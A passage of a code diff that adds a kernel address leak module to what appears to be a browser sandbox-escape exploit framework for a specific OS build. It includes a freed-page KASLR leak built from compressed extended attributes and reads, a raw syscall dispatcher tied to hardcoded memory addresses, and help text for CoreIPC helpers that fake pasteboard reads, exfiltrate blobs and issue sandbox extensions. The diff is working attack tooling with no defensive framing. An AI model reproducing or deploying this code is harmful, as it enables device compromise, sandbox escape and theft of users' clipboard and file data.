+        var sc = setCompressed(res.fd, opts);
+        res.flag = sc;
+        if (!sc.ok) return res;
+        res.fstat = fstat(res.fd);
+        var rd = readOnce(res.fd, opts);
+        if (!rd.ok) { res.read = rd; return res; }
+        res.read = { ok: true, n: rd.n };
+        res.stats = analyze(rd.view, opts);
+        if (opts.returnBytes) res.bytes = new Uint8Array(rd.view);
+        if (opts.returnHex) res.hex = hexOf(rd.view);
+        res.ok = true;
+        return res;
+      } catch (e) {
+        return fail("throw", { m: String(e && e.message || e) });
+      } finally {
+        if (opened && opened.fds && opened.fds.length) {
+          try { res.close = closeFds(opened.fds); } catch (eC) {}
+        } else if (opened && opened.fd != null) {
+          try { res.close = closeFd(opened.fd); } catch (eC) {}
+        }
+        if (opts.unlink && res.path) {
+          try { res.unlink = unlinkPath(res.path); } catch (eU) {}
+        }
+      }
+    }
+
+    function run(n, opts) {
+      opts = opts || {};
+      n = Number(n || 0);
+      var reuse = opts.reuse !== false;
+      var out = { ok: false, requested: n, done: 0, successes: 0, reused: reuse,
+                  totalForeign: 0, samplesWithForeign: 0,
+                  totalChainPages: 0, totalKptrs: 0, maxChain: 0,
+                  samples: [] };
+      var t0 = Date.now();
+      var maxMs = opts.maxMs == null ? 30000 : Number(opts.maxMs);
+      var sess = null;
+      try {
+        if (reuse) {
+          sess = openSession(opts);
+          if (!sess.ok) { out.e = sess.e; out.session = sess; return out; }
+          out.path = sess.path; out.fd = sess.fd;
+        }
+        for (var i = 0; i < n; i++) {
+          if (maxMs > 0 && Date.now() - t0 > maxMs) { out.budget = true; break; }
+          var r = reuse ? sampleOn(sess, opts) : one(opts);
+          out.done++;
+          var st = r.stats || null;
+          if (r.ok) {
+            out.successes++;
+            if (st) {
+              out.totalForeign += st.foreign;
+              if (st.foreign > 0) out.samplesWithForeign++;
+              out.totalChainPages += st.chainPages;
+              out.totalKptrs += st.kptrCount;
+              if (st.chainBest > out.maxChain) out.maxChain = st.chainBest;
+            }
+          }
+          if (opts.keep) out.samples.push(r);
+          else {
+            out.samples.push({ ok: r.ok, e: r.e, path: r.path,
+              foreign: st ? st.foreign : null,
+              nonzero: st ? st.nonzero : null,
+              chainPages: st ? st.chainPages : null,
+              chainBest: st ? st.chainBest : null,
+              kptrCount: st ? st.kptrCount : null,
+              flags: r.fstat && r.fstat.ok ? r.fstat.flags : null });
+          }
+          if (!r.ok && opts.stopOnError) break;
+        }
+      } finally {
+        if (sess) {
+          try { out.close = sess.close(); } catch (eC) {}
+          if (opts.unlink) { try { out.unlink = sess.unlink(); } catch (eU) {} }
+        }
+      }
+      out.elapsedMs = Date.now() - t0;
+      out.ok = out.done > 0 && out.successes === out.done;
+      return out;
+    }
+
+    function gates() {
+      var base = b2.gates();
+      var req = ["sandboxContainerPathForPid", "open", "mkstempDprotected",
+                 "fsetxattr", "fsetattrlist", "pread", "close", "fstat64",
+                 "unlink"];
+      var rows = {}, all = !!(base && base.ok);
+      for (var i = 0; i < req.length; i++) {
+        var g = base && base.gates ? base.gates[req[i]] : null;
+        rows[req[i]] = g || { ok: false, why: "missing" };
+        if (!g || !g.ok) all = false;
+      }
+      return { ok: all, base: base, gates: rows, xattrHex: KASLR_XATTR_HEX,
+               constants: { plain: KASLR_PLAIN, size: KASLR_SIZE,
+                            kvaBand: "0x" + state.kvaBand.toString(16) } };
+    }
+
+    return {
+      VERSION: VERSION,
+      PLAIN: KASLR_PLAIN,
+      SIZE: KASLR_SIZE,
+      XATTR_HEX: KASLR_XATTR_HEX,
+      gates: gates,
+      containerPath: containerPath,
+      uniquePath: uniquePath,
+      openFile: openFile,
+      mkstempFile: mkstempFile,
+      setXattr: setXattr,
+      setCompressed: setCompressed,
+      fstat: fstat,
+      readOnce: readOnce,
+      closeFd: closeFd,
+      closeFds: closeFds,
+      ftruncateFd: ftruncateFd,
+      truncatePath: truncatePath,
+      unlinkPath: unlinkPath,
+      analyze: analyze,
+      sampleOn: sampleOn,
+      openSession: openSession,
+      one: one,
+      run: run,
+      dataPtr: dataPtr,
+      hexOf: hexOf,
+      bytesOfHex: bytesOfHex,
+      state: state
+    };
   }
 
   /* ---- CoreIPC API ------------------------------------------------------ */
@@ -3637,13 +4466,21 @@
   function makeApi(win) {
     win = win || root;
     var b2 = makeB2(win);
+    var kaslr = makeKaslr(win, b2);
     var coreipc = makeCoreIPC(win, b2);
     var api = {
       VERSION: VERSION,
       win: win,
       b2: b2,
+      kaslr: kaslr,
       coreipc: coreipc,
-      gates: function () { return { b2: b2.gates(), coreipc: coreipc.gates() }; },
+      ERRNO_ADDR: "0x" + ERRNO_ADDR.toString(16),
+      errno: function () { return readErrno(api.win); },
+      errnoName: errnoName,
+      gates: function () {
+        return { b2: b2.gates(), kaslr: kaslr.gates(),
+                 coreipc: coreipc.gates() };
+      },
       attach: function (sysObj, targetWin) {
         var tw = targetWin || win;
         var s = sysObj || (tw && (tw.sys || tw.NCSYS)) || null;
@@ -3651,11 +4488,15 @@
         try {
           if (tw && tw !== win) {
             b2 = makeB2(tw);
+            kaslr = makeKaslr(tw, b2);
             coreipc = makeCoreIPC(tw, b2);
-            api.b2 = b2; api.coreipc = coreipc; api.win = tw;
+            api.b2 = b2; api.kaslr = kaslr; api.coreipc = coreipc; api.win = tw;
           }
           s.b2 = b2;
+          s.kaslr = kaslr;
           s.coreipc = coreipc;
+          s.errno = api.errno;
+          s.errnoName = api.errnoName;
           s.callX05B2 = b2.call;
           s.x05b2 = b2.call;
           try {
@@ -3667,8 +4508,10 @@
             if (typeof s.help === "function") {
               var hp = s.help();
               if (hp && typeof hp === "object") {
-                hp.b2 = "sys.b2.{gates,call,mmap,machVmUpdate,selfTest} -- Air 24A437 true x0-x5 B2 dispatcher (CG 0x1e8fd8938/0x1e8fdb650, setter 0x2d2905c68 copies), full 6-arg _mmap and _mach_vm_update helpers";
+                hp.b2 = "sys.b2.{gates,call,mmap,machVmUpdate,selfTest} -- Air 24A437 true x0-x5 B2 dispatcher (CG 0x1e8fd8938/0x1e8fdb650, setter 0x2d2905c68 copies), full 6-arg _mmap and _mach_vm_update helpers; named calls include open/mkstempDprotected/fsetxattr/fsetattrlist/pread/close/fstat64/unlink/sandboxContainerPathForPid";
                 hp.mmap = "sys.mmap(optsOrPositional) -- alias of sys.b2.mmap, full six-argument _mmap wrapper (addr,len,prot,flags,fd,off); safe validation; legacy fixed anonymous page wrapper remains at sys.mmapLegacy/sys.mapPage/sys.mmapFixed";
+                hp.errno = "sys.errno() / sys.errnoName(n) -- read the 24A437 static libsystem _errno (0x2702346c8+S) after a failed B2 syscall call to distinguish ENOSPC/EACCES/EPERM/EINVAL/etc; returns {ok,value,name,addr,S}; KASLR file-primitive failures also include numeric errno";
+                hp.kaslr = "sys.kaslr.{gates,containerPath,openFile,mkstempFile,openSession,sampleOn,setXattr,setCompressed,fstat,readOnce,closeFd,closeFds,ftruncateFd,truncatePath,unlinkPath,analyze,one,run} -- LZFSE/decmpfs freed-page KASLR leak building blocks (58-byte bvxn xattr, fsetattrlist UF_COMPRESSED, 64 KiB pread, foreign-page/frame-chain stats); ftruncateFd/truncatePath shrink pressure temp files to 1 byte because unlink is sandbox-denied";
                 hp.coreipc = "sys.coreipc.{gates,anchor,netAnchor,wake,netWake,send,sendNet,pumpIncoming,sendSyncRead,title,urlbar,grantPaths,grantPasteboard,registerBlob,registerBlobURL,bindBlob,registerFileBlob,pasteboardChangeCount,pasteboardReadString,pasteboardReadBuffer,pasteboardAllItemInfo,pasteboardTypes,clipboardString,clipboardURL,readGrantTokens,consumeSandboxExtension,consumeGrantedToken,issueSandboxExtension,parseSandboxToken} -- A1 Connection+0x48 freeze/patch/wake CoreIPC sender (parent+Net), bounded incoming pump, fake PendingSyncReply pasteboard reads, blob 0x026d/0x0269 exfil and sandbox extension helpers";
               }
             }
@@ -3687,8 +4530,12 @@
     B2_LAYOUT: B2_LAYOUT,
     B2_NAMES: B2_NAMES,
     COREIPC_ADDR: COREIPC_ADDR,
+    ERRNO_ADDR: "0x" + ERRNO_ADDR.toString(16),
+    readErrno: readErrno,
+    errnoName: errnoName,
     makeApi: makeApi,
     makeB2: makeB2,
+    makeKaslr: makeKaslr,
     makeCoreIPC: makeCoreIPC,
     Enc: Enc,
     buildHeader: buildHeader,
